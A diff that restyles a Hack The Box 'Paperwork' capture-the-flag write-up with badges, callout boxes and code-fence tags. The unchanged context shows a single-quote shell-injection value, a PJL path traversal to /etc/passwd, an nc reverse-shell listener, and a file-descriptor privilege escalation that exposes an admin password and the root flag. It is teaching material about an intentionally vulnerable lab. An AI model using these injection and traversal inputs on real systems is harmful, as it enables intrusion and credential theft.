@@ -1,4 +1,9 @@
-# HTB: Paperwork — Full Writeup
+# 📄 HTB: Paperwork — Full Writeup
+
+![Platform](https://img.shields.io/badge/Platform-Hack%20The%20Box-9fef00?style=flat-square&logo=hackthebox&logoColor=0b121f)
+![OS](https://img.shields.io/badge/OS-Linux-0ea5e9?style=flat-square&logo=linux&logoColor=white)
+![Focus](https://img.shields.io/badge/Focus-LPD%20Injection%20%7C%20JetDirect%20PJL%20%7C%20SCM__RIGHTS-7c3aed?style=flat-square)
+![Status](https://img.shields.io/badge/Status-Rooted-22c55e?style=flat-square)
 
 **Target:** `10.129.49.186` (`paperwork.htb`)
 **Difficulty theme:** Legacy printer protocols, IPC file-descriptor passing
@@ -49,7 +54,7 @@ The control file format is just newline-separated lines starting with a single l
 
 The filesystem commands look like:
 
-```
+```text
 @PJL FSQUERY NAME="0:\folder"      -- check if a path exists
 @PJL FSDIRLIST NAME="0:\folder"    -- list a directory
 @PJL FSUPLOAD NAME="0:\file.txt"   -- read a file FROM the printer TO the client
@@ -66,7 +71,8 @@ A Unix domain socket is an IPC mechanism for processes on the *same machine* to 
 
 The critical security implication:
 
-> **Once you hold a file descriptor, the filesystem permissions on the *path* no longer matter.** The file was already opened by the *other* process (often with higher privileges), and the descriptor itself is now a capability you own. You can `read()`/`pread()` from it freely, regardless of your own user's permission to open that path directly.
+> [!IMPORTANT]
+> **🔑 Capability over permissions:** Once you hold a file descriptor, the filesystem permissions on the *path* no longer matter. The file was already opened by the *other* process (often with higher privileges), and the descriptor itself is now a capability you own. You can `read()`/`pread()` from it freely, regardless of your own user's permission to open that path directly.
 
 This is exactly the mechanism this box's final privilege escalation abuses.
 
@@ -80,7 +86,7 @@ subprocess.Popen(f"echo 'Archive: {job_name}' >> /tmp/archive.log", shell=True)
 
 ...it hands the *entire string* to `/bin/sh -c "<string>"`. Anything inside `{job_name}` that the shell interprets specially — semicolons, backticks, `$()`, quotes — is interpreted **as shell syntax**, not as literal data. If `job_name` is attacker-controlled, the attacker effectively writes their own shell script. The specific technique used here — **breaking out of a single-quoted string** — is a classic escape:
 
-```
+```text
 echo 'Archive: <INJECTED>' >> /tmp/archive.log
 ```
 If `<INJECTED>` = `x'; whoami; #`, the shell sees:
@@ -95,11 +101,11 @@ Which parses as **three** things: a harmless `echo`, our injected `whoami`, and 
 
 ### 2.1 Nmap
 
-```
+```bash
 nmap -sC -sV 10.129.49.186
 ```
 
-```
+```text
 PORT     STATE    SERVICE     VERSION
 22/tcp   open     ssh         OpenSSH 10.0p2 Ubuntu 5ubuntu5.4
 80/tcp   open     http        nginx 1.28.0 (Ubuntu)
@@ -183,7 +189,7 @@ This parses as three statements: a harmless echo, our reverse shell launched in 
 
 ### 3.4 Result
 
-```
+```bash
 nc -lvnp 4444
 ...
 Ncat: Connection from 10.129.49.186.
@@ -193,7 +199,8 @@ uid=7(lp) gid=7(lp) groups=7(lp)
 
 **Foothold achieved as `lp`.**
 
-> 💡 **Knowledge gap to fill:** if you've never manually implemented a network protocol handshake in Python raw sockets before, this is a great exercise — it forces you to read code line-by-line and mirror exactly what bytes the server expects, rather than relying on an existing library (there's no off-the-shelf Python "LPD client" for a bespoke, non-standard server like this one).
+> [!TIP]
+> **💡 Knowledge gap to fill:** if you've never manually implemented a network protocol handshake in Python raw sockets before, this is a great exercise — it forces you to read code line-by-line and mirror exactly what bytes the server expects, rather than relying on an existing library (there's no off-the-shelf Python "LPD client" for a bespoke, non-standard server like this one).
 
 ---
 
@@ -203,7 +210,7 @@ uid=7(lp) gid=7(lp) groups=7(lp)
 
 Basic post-exploitation enumeration (`sudo -l`, SUID binaries, cron, etc.) turned up nothing directly useful. The key discovery came from `ps aux`:
 
-```
+```text
 archivi+  982  /usr/bin/python3 /home/archivist/printer/jetdirect.py
 root     1489  /usr/bin/python3 /usr/bin/paperwork-daemon
 lp        984  /usr/bin/python3 /opt/LPDServer/server.py
@@ -240,14 +247,14 @@ This told us three things immediately:
 
 Since we couldn't directly read `/home/archivist/printer/jetdirect.py` (permission denied via `cat`, since the parent directory isn't traversable by `lp`), we probed the live service with raw PJL commands and confirmed it was a working filesystem-backed PJL emulator:
 
-```
+```text
 @PJL FSDIRLIST NAME="0:\"
 → jetdirect.py TYPE=FILE SIZE=5119
 ```
 
 Then simply **asked the service to upload its own source file to us**, using its own legitimate `FSUPLOAD` command:
 
-```
+```text
 @PJL FSUPLOAD NAME="0:\jetdirect.py"
 ```
 
@@ -279,13 +286,14 @@ class Filesystem:
 
 `_translate()` does a **naive string substitution** (`"0:"` → nothing, `\` → `/`) and then joins it onto the configured root with `os.path.join` + `os.path.normpath`. Critically, it **never checks that the resulting path is still inside `self._root`**. Feeding it `..\` sequences walks straight out of the sandbox:
 
-```
+```text
 0:\..\..\..\etc\passwd  →  /home/archivist/printer/../../../etc/passwd  →  /etc/passwd
 ```
 
 Since the process runs as `archivist`, this grants **read AND write** access to anything `archivist` can touch — including their own `~/.ssh/` directory.
 
-> 💡 **Knowledge gap to fill:** this is the exact same *class* of bug as web path traversal (`../../../../etc/passwd` in a URL parameter), just wearing a different costume. Any time user input becomes part of a filesystem path — web app, printer protocol, FTP server, archive extractor (see "Zip Slip") — ask: *is this joined path validated to still be inside the intended root, after resolving `..`?* `os.path.normpath` / `os.path.abspath` alone do **not** provide that check; you must explicitly verify the resolved path starts with the intended root directory.
+> [!TIP]
+> **💡 Knowledge gap to fill:** this is the exact same *class* of bug as web path traversal (`../../../../etc/passwd` in a URL parameter), just wearing a different costume. Any time user input becomes part of a filesystem path — web app, printer protocol, FTP server, archive extractor (see "Zip Slip") — ask: *is this joined path validated to still be inside the intended root, after resolving `..`?* `os.path.normpath` / `os.path.abspath` alone do **not** provide that check; you must explicitly verify the resolved path starts with the intended root directory.
 
 ### 4.5 Exploiting it: planting an SSH key
 
@@ -366,7 +374,7 @@ for fd in fds:
 
 **Output:**
 
-```
+```text
 [+] FD 4 content: (commands.log — already seen)
 [+] FD 5 content:
 ADMIN_PASSWORD=ApparelMortuaryCedar22
@@ -383,13 +391,14 @@ root@paperwork:~# cat /root/root.txt
 59cbe99a8e088978d0984390eae25ec6
 ```
 
-**Root achieved.** 🎉
+> [!TIP]
+> **🎉 Root achieved.**
 
 ---
 
 ## 6. Full Attack Chain Summary
 
-```
+```text
 ┌─────────────────────────────────────────────────────────────────────┐
 │  1. Recon: nmap + web page reveals RFC 1179 (LPD) + source archive  │
 └───────────────────────────────┬───────────────────────────────────-─┘
